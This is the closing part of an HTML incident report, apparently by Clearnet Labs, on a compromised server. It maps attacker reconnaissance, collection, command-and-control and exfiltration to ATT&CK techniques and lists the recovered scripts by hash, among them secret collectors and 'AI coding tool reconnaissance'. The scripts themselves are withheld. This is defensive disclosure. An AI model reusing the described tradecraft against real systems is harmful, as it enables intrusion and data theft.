+<tr><td>Discovery</td><td>T1046 Network Service Discovery; T1018 Remote System Discovery; T1135 Network Share Discovery</td><td>nmap sweeps, ARP sweeps, anonymous SMB listing</td></tr>
+<tr><td>Collection</td><td>T1005 Data from Local System; T1560.001 Archive via Utility</td><td>Database dumps and files archived with <code>tar</code></td></tr>
+<tr><td>Command and Control</td><td>T1071.001 Web Protocols; T1105 Ingress Tool Transfer</td><td>HTTP poller; scripts fetched from <code>/f/</code></td></tr>
+<tr><td>Exfiltration</td><td>T1041 Exfiltration Over C2 Channel</td><td>Archives posted to <code>/loot</code></td></tr>
+</table></div>
+</section>
+
+<section id="artefacts" class="wide">
+<h2>Script register</h2>
+<p>Files recovered from the compromised server. Hashes are of the files as found. We haven't published the scripts themselves, but we'll share them with vetted defenders on request. Email <a href="mailto:hello@clearnetlabs.com.au">hello@clearnetlabs.com.au</a>.</p>
+<div class="tbl"><table>
+<tr><th>File</th><th>Time (UTC)</th><th>Size</th><th>What it does</th><th>SHA256</th></tr>
+<tr><td><code>.awvc</code> (3 copies)</td><td class="t">26 Nov 06:47</td><td>446 B</td><td>Per-minute poller</td><td>Not listed: the file embeds the victim's address, so its hash differs per victim. Use the YARA rule.</td></tr>
+<tr><td><code>www</code> crontab</td><td class="t">26 Nov 06:16</td><td>199 B</td><td>Runs the poller every minute</td><td class="h">86e5b8856f71ffee1f565d5071eb29c81069e59a1519d74bb37e6c07a722ef1e</td></tr>
+<tr><td><code>/tmp/.awvm</code> (master.sh)</td><td class="t">26 Nov 06:16</td><td>8,509 B</td><td>Collector: recon, secrets, keys, inventory; starts scanner</td><td class="h">861f4abec98a03aee11d148ef4dd96e1fb9c6562e8c8d359e3eee20d76441e15</td></tr>
+<tr><td><code>/tmp/.ns2.sh</code> (scan2.sh)</td><td class="t">26 Nov 06:16</td><td>3,078 B</td><td>Internal discovery and port scan</td><td class="h">e24c8c160ff952306f4b2e9b2a47ecfd91df91d3793dce1e75262b80bbc22c3f</td></tr>
+<tr><td><code>/tmp/s1.sh</code></td><td class="t">26 Nov 06:47</td><td>13,891 B</td><td>Stage 1: secrets, keys, database dumps, upload to <code>/loot</code></td><td class="h">504e469628eaa82b51d3b28a4778f412d2c38b3fac168facbc3e7e773c48f06e</td></tr>
+<tr><td><code>/tmp/s3.sh</code></td><td class="t">26 Nov 07:01</td><td>14,358 B</td><td>S2V3 exhaustive internal enumeration</td><td class="h">4dd000667a365341fcfed797bf38bc4543fb89c2badecf2b1d52f2de6e920086</td></tr>
+<tr><td><code>/tmp/.ns3q</code> (scan3.sh)</td><td class="t">26 Nov 07:06</td><td>7,271 B</td><td>Interior /24 scan</td><td class="h">83f054abfe9bc23784bf7ee2c5dcba84cfadfbde726ee2547ff4c9e9e4e7686c</td></tr>
+<tr><td><code>/tmp/.f2.sh</code></td><td class="t">26 Nov 07:07</td><td>4,384 B</td><td>Targeted file collection</td><td class="h">aa24fc900aa1b720cfe512cb0379bdd6e5487cecd86d58e6663882a3d8902a61</td></tr>
+<tr><td><code>/tmp/s2.sh</code>, <code>/tmp/.s2.sh</code></td><td class="t">26 Nov 07:16 and 07:22</td><td>14,759 B</td><td>Earlier sweep version (one run logged shell errors)</td><td class="h">7b388617b1bbb36630ee7c71d5c1614c94b942bf328bc0bbefee64c2370bc47e</td></tr>
+<tr><td><code>slides/p56dcc034.shtml</code>, <code>pf527cc7a.shtml</code></td><td class="t">26 Nov 09:21</td><td>81 B</td><td>Server-side include probe</td><td class="h">b1986505e18c4454bf006e66ea5d18db9d16f161d2bcfb93c1b9a8b27098f50c</td></tr>
+<tr><td><code>slides/k7483.sh</code></td><td class="t">26 Nov 11:30</td><td>1,573 B</td><td>AI coding tool reconnaissance</td><td class="h">89a37b5ebe318d7b81b14811fb211f6ca83cf16478b2be2ec95457fc8847268e</td></tr>
+<tr><td><code>slides/k7356.sh</code></td><td class="t">26 Nov 11:55</td><td>1,573 B</td><td>AI coding tool reconnaissance</td><td class="h">262f53e80a7223aac727c7ba67fe55476f8bc3d8d28c741f9e20f08754cc053e</td></tr>
+</table></div>
+</section>
+<p class="note">This report draws on a single Clearnet Labs investigation.</p>
+</article>
+</div>
+
+<footer><div class="wrap">&copy; 2026 Clearnet Labs. <a href="https://clearnetlabs.com.au/">clearnetlabs.com.au</a></div></footer>
+<script>if(matchMedia("(max-width: 960px)").matches){document.getElementById("toc").open=false}</script>
+</body>
+</html>
